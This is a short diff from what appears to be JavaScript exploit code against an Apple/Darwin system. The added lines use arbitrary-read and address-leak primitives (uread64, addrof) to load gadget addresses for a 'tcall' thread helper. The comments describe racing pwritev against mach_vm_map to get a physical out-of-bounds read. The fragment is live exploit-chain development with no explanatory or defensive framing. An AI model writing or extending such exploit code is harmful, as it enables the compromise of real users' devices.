@@ -816,6 +816,16 @@
     go_sync_ptr = free_thread_arg + 0x28n;
     race_sync_ptr = free_thread_arg + 0x30n;
     // === tcall setup: race thread creation helper ===
+    // Re-read tcall gadgets directly from func_offsets_buffer (don't rely on pe_stage_1 globals)
+    let _fbuf = uread64(addrof(func_offsets_array) + 0x10n);
+    let _tidx = 19n;
+    let _set_x30_gadget = uread64(_fbuf + _tidx * 0x8n); _tidx += 1n;
+    tcall_RLG  = uread64(_fbuf + _tidx * 0x8n); _tidx += 1n;
+    tcall_CRLG = uread64(_fbuf + _tidx * 0x8n); _tidx += 1n;
+    tcall_CSSG = uread64(_fbuf + _tidx * 0x8n); _tidx += 1n;
+    tcall_DSSG = uread64(_fbuf + _tidx * 0x8n); _tidx += 1n;
+    tcall_X0LG = uread64(_fbuf + _tidx * 0x8n); _tidx += 1n;
+    tcall_DG   = uread64(_fbuf + _tidx * 0x8n); _tidx += 1n;
     // Each physical_oob_read_mo iteration creates a fresh tcall thread that:
     //   nanosleep(500us) → mach_vm_map(OVERWRITE with MO) → return
     // The main thread races pwritev against the thread's mach_vm_map.
